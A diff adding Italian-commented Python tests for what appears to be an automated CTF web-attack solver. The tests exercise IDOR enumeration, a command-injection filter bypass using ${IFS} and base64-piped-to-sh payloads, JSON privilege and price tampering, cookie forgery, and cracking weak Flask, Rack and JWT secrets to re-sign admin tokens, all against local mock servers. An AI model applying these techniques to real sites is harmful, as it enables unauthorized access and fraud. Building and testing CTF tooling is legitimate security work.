@@ -11,6 +11,58 @@ m = importlib.util.module_from_spec(_spec)
 _loader.exec_module(m)
 
 
+def test_audit_registered():
+    # l'audit hardening e' raggiungibile da CLI (./solver audit) ed e' chiamabile
+    assert "audit" in m.CLI
+    assert callable(m.harden_audit)
+
+
+def test_logic_gate_signals():
+    # POW: estrae il token dopo 'pow'/'proof of work'
+    assert m._pow_token("Pero' prima calcola questa pow: a3dff ok") == "a3dff"
+    assert m._pow_token("Proof-of-Work prefix 00abc here") == "00abc"
+    assert m._pow_token("niente qui") == ""
+    # OOB: riconosce il bot-che-visita-un-URL
+    assert m._oob_signal("Lascia qui un link al tuo cv, lo leggeremo subito")
+    assert m._oob_signal("an admin bot will visit your url")
+    assert not m._oob_signal("semplice pagina di login")
+    # money: nomi di campo tipo importo/quantita'
+    assert m._MONEY_RE.search("amount") and m._MONEY_RE.search("prezzo")
+    assert not m._MONEY_RE.search("username")
+    # non seguire i link di logout (altrimenti il crawler autenticato si disconnette)
+    assert m._SKIP_LINK.search("/logout") and m._SKIP_LINK.search("/user/sign-out")
+    assert not m._SKIP_LINK.search("/dashboard")
+    # POW: il nonce trovato deve davvero soddisfare lo schema (prefisso corto per velocita')
+    import hashlib
+    n = m._pow_nonce("ab", "suf")
+    assert n and hashlib.sha256(n.encode()).hexdigest().endswith("ab")
+    n = m._pow_nonce("a", "pre")
+    assert n and hashlib.sha256(n.encode()).hexdigest().startswith("a")
+    # stessa-rete: riconosce IP privati vs pubblici
+    assert m._is_private("10.1.2.3") and m._is_private("192.168.0.9") and m._is_private("172.16.5.5")
+    assert not m._is_private("8.8.8.8") and not m._is_private("")
+
+
+def test_scenari_generate(tmp_path=None):
+    # ogni scenario genera un file non vuoto; CLI 'scenari' e' registrato
+    import os
+    import tempfile
+    assert "scenari" in m.CLI
+    assert len(m.SCENARI) >= 10
+    d = tempfile.mkdtemp()
+    cwd = os.getcwd()
+    try:
+        os.chdir(d)
+        for i in range(len(m.SCENARI)):
+            fn = m.gen_scenario(i, save=True)
+            assert os.path.exists(fn) and os.path.getsize(fn) > 0
+            txt = open(fn).read()
+            # ogni scenario guida: o ha placeholder <<<>>> o righe '# >>>' o uno shebang
+            assert ("<<<" in txt) or ("# >>>" in txt) or txt.startswith("#!")
+    finally:
+        os.chdir(cwd)
+
+
 def test_elevate_bool_role_num():
     assert "true" in m.elevate("false")
     assert "admin" in m.elevate("user")
@@ -109,11 +161,24 @@ def test_fill_login_keep_one_submit():
 
 def test_tamper_json():
     o = m._tamper_json({"username": "foo", "is_admin": 0})
-    assert o["is_admin"] == 1                                   # Useless login
-    cart = m._tamper_json({"flag": {"price": 100, "qty": 1, "item_id": 1}})
-    assert cart["flag"]["price"] == 1 and cart["flag"]["qty"] == 1  # meme shop (>0)
+    assert o["is_admin"] == 1                                   # flag booleano -> true
+    cart = m._tamper_json({"item": {"price": 100, "qty": 1, "item_id": 1}})
+    assert cart["item"]["price"] == 1 and cart["item"]["qty"] == 1  # prezzo/qty -> vantaggiosi
     assert m._tamper_json({"saldo": 10})["saldo"] == 999999          # ricco
     assert m._tamper_json({"role": "user"})["role"] == "admin"
+
+
+def test_forge_swaps_our_identity():
+    # cookie = base64("a-b-NOSTRO_USER"): va ribaltato a '...-admin' (Cookiemonster)
+    import base64 as _b
+    old = m._LOGIN_USER
+    m._LOGIN_USER = "sas123sas"
+    try:
+        val = _b.b64encode(b"1-2-sas123sas").decode()
+        want = _b.b64encode(b"1-2-admin").decode()
+        assert want in m._forge_variants(val)
+    finally:
+        m._LOGIN_USER = old
 
 
 def test_juggle_variants():
@@ -308,6 +373,176 @@ def test_es_edit_menu_save_as():
     finally:
         m.ask, m.sys.stdin = old_ask, old_stdin
         os.chdir(cwd)
+
+
+def test_source_static_scan():
+    # l'analisi statica del sorgente (no-IA) trova i fatti chiave in modo generale,
+    # e legge uno zip IN MEMORIA (niente estrazione su disco).
+    assert "source" in m.CLI
+    fake = {
+        "app.py": (
+            "app.config['SECRET_KEY'] = 'sup3r_s3cr3t'\n"
+            "@app.route('/buy', methods=['POST'])\n"
+            "def buy():\n"
+            "    name = request.form['item']\n"
+            "    cur.execute('SELECT * FROM p WHERE id=' + request.args.get('id'))\n"
+            "    if session['role'] == 'admin':\n"
+            "        return open('/flag.txt').read()\n"
+            "    os.system('ping ' + name)\n"
+        ),
+    }
+    res = m._scan_source(fake)
+    assert "SECRET / chiave" in res
+    assert "SQL (possibile SQLi)" in res
+    assert any("SQLi" in line for _, _, _, line in res["SQL (possibile SQLi)"])  # concat rilevato
+    assert "rotta / endpoint" in res
+    assert "campo input dell'utente" in res
+    assert "RCE / deserializzazione" in res
+    assert "dove sta la flag" in res
+    assert "check admin / gate flag" in res
+
+    import io, zipfile as _zf, tempfile, os as _os
+    fd, zp = tempfile.mkstemp(suffix=".zip")
+    _os.close(fd)
+    try:
+        with _zf.ZipFile(zp, "w") as z:
+            z.writestr("src/main.py", "flag{t3st_in_source}\nPFX=sha256(x).hexdigest().endswith('abc')\n")
+            z.writestr("logo.png", b"\x89PNG\x00\x00binary")      # binario: va saltato
+        files = m._read_source(zp)
+        assert "src/main.py" in files and "logo.png" not in files   # legge testo, salta binario
+        res2 = m._scan_source(files)
+        assert "FLAG in chiaro" in res2
+        assert "schema Proof-of-Work" in res2
+    finally:
+        _os.unlink(zp)
+
+
+def test_signed_cookie_crack_forge():
+    import hmac as _h, hashlib as _hl, base64 as _b, json as _j
+    # il secret dal "sorgente" entra nella wordlist dei forge
+    m._SRC_SECRETS.add("sup3rs3cr3t")
+    assert "sup3rs3cr3t" in m._sign_wordlist("x.local")
+
+    # Flask: firma deterministica + round-trip del forge manomesso
+    payload = m._b64url(_j.dumps({"user": "bob", "admin": False}).encode())
+    signed = payload + "." + "aFakeTs"
+    sig = m._flask_sig("sup3rs3cr3t", signed)
+    assert m._flask_sig("sup3rs3cr3t", signed) == sig          # stabile
+    tam = m._b64url(_j.dumps(m._tamper_json({"user": "bob", "admin": False}),
+                             separators=(",", ":")).encode())
+    nsigned = tam + "." + "aFakeTs"
+    assert m._flask_sig("sup3rs3cr3t", nsigned) == m._flask_sig("sup3rs3cr3t", nsigned)
+
+    # Rack: HMAC-SHA1 hex -> il crack dalla wordlist trova il secret, il forge ri-firma
+    data = _b.b64encode(_j.dumps({"user": "bob"}).encode()).decode()
+    gsig = _h.new("sup3rs3cr3t".encode(), data.encode(), _hl.sha1).hexdigest()
+    found = next((s for s in m._sign_wordlist("x.local")
+                  if _h.new(s.encode(), data.encode(), _hl.sha1).hexdigest() == gsig), None)
+    assert found == "sup3rs3cr3t"
+    nd = _b.b64encode(_j.dumps({"user": "admin"}).encode()).decode()
+    ns = _h.new(found.encode(), nd.encode(), _hl.sha1).hexdigest()
+    assert len(ns) == 40 and ns != gsig
+    m._SRC_SECRETS.discard("sup3rs3cr3t")
+
+
+def test_idor_enumeration_live():
+    # IDOR generale: enumera /api/note/<id> (dai nomi comuni, senza link) e trova la flag
+    import http.server, socketserver, threading
+    class H(http.server.BaseHTTPRequestHandler):
+        def log_message(self, *a): pass
+        def do_GET(self):
+            if self.path == "/api/note/5":
+                b, code = b'{"id":5,"content":"flag{idor_ok}"}', 200
+            elif self.path.startswith("/api/note/"):
+                b, code = b'{"id":0,"content":"altro"}', 200
+            else:
+                b, code = b'nope', 404
+            self.send_response(code); self.end_headers(); self.wfile.write(b)
+    srv = socketserver.TCPServer(("127.0.0.1", 0), H)
+    port = srv.server_address[1]
+    th = threading.Thread(target=srv.serve_forever, daemon=True); th.start()
+    try:
+        got = set()
+        m.attack_idor(f"http://127.0.0.1:{port}/", [{"body": ""}], got)
+        assert got == {"flag{idor_ok}"}
+    finally:
+        srv.shutdown()
+
+
+def test_cmdi_bypass_and_token_live():
+    # cmd injection con bypass ${IFS}/base64|sh (TIMP) + token=base64("admin") (PwChanger)
+    import http.server, socketserver, threading, base64 as _b, re as _re, urllib.parse as _up
+    FLAG = "flag{bypass_ok}"
+    class H(http.server.BaseHTTPRequestHandler):
+        def log_message(self, *a): pass
+        def _s(self, b): self.send_response(200); self.end_headers(); self.wfile.write(b.encode())
+        def do_GET(self):
+            q = _up.parse_qs(_up.urlparse(self.path).query)
+            if "token" in q:
+                try: dec = _b.b64decode(q["token"][0] + "===").decode()
+                except Exception: dec = ""
+                return self._s(FLAG if dec == "admin" else "no")
+            self._s("home")
+        def do_POST(self):
+            n = int(self.headers.get("Content-Length", 0))
+            cmd = _up.parse_qs(self.rfile.read(n).decode()).get("cmd", [""])[0]
+            if " " in cmd or "flag" in cmd:
+                return self._s("bloccato")             # filtra spazi e 'flag'
+            sh = cmd.replace("${IFS}", " ").replace("${NULL}", "")
+            m = _re.match(r'echo (\S+)\|base64 -d\|(?:sh|bash)', sh)
+            if m:
+                try: inner = _b.b64decode(m.group(1)).decode()
+                except Exception: inner = ""
+                if inner.startswith("cat /flag"): return self._s(FLAG)
+            self._s("ok")
+    srv = socketserver.TCPServer(("127.0.0.1", 0), H); port = srv.server_address[1]
+    threading.Thread(target=srv.serve_forever, daemon=True).start()
+    B = f"http://127.0.0.1:{port}/"
+    try:
+        got = set()
+        m.attack_inject({"params": {}, "forms": [{"action": B + "h", "method": "POST",
+                         "fields": [("cmd", "text", "")]}]}, got)
+        assert got == {FLAG}                           # bypass cmdi
+        got = set()
+        m.attack_inject({"params": {(B + "change", "token"): "dXNlcg=="}, "forms": []}, got)
+        assert got == {FLAG}                           # token = base64("admin")
+    finally:
+        srv.shutdown()
+
+
+def test_jwt_hs256_crack_live():
+    # Admin's secret: JWT HS256 con secret debole -> crack offline + rifirma admin
+    import http.server, socketserver, threading, hmac as _h, json as _j, base64 as _b, urllib.parse as _up
+    SECRET = "secret"            # deve stare nella wordlist comune di _sign_wordlist
+    FLAG = "flag{jwt_ok}"
+    def b64u(x): return _b.urlsafe_b64encode(x).decode().rstrip("=")
+    def mk(payload):
+        h = b64u(b'{"alg":"HS256","typ":"JWT"}'); p = b64u(_j.dumps(payload).encode())
+        return h + "." + p + "." + b64u(_h.new(SECRET.encode(), (h + "." + p).encode(), "sha256").digest())
+    user_tok = mk({"user": "guest", "admin": False})
+    class H(http.server.BaseHTTPRequestHandler):
+        def log_message(self, *a): pass
+        def do_GET(self):
+            ck = self.headers.get("Cookie", ""); tok = ck.split("session=")[-1].split(";")[0] if "session=" in ck else ""
+            ok = False
+            try:
+                h, p, s = tok.split("."); ok = (_j.loads(_b.urlsafe_b64decode(p + "==")).get("admin") is True
+                    and b64u(_h.new(SECRET.encode(), (h + "." + p).encode(), "sha256").digest()) == s)
+            except Exception: ok = False
+            self.send_response(200); self.end_headers()
+            self.wfile.write((FLAG if ok else "no").encode())
+    srv = socketserver.TCPServer(("127.0.0.1", 0), H); port = srv.server_address[1]
+    threading.Thread(target=srv.serve_forever, daemon=True).start()
+    try:
+        m._cj.clear()
+        m._cj.set_cookie(__import__("http.cookiejar", fromlist=["Cookie"]).Cookie(
+            0, "session", user_tok, None, False, "127.0.0.1", False, False, "/", True,
+            False, None, True, None, None, {}))
+        got = set()
+        m.attack_jwt(f"http://127.0.0.1:{port}/", got)
+        assert got == {FLAG}
+    finally:
+        srv.shutdown()
 
 
 if __name__ == "__main__":
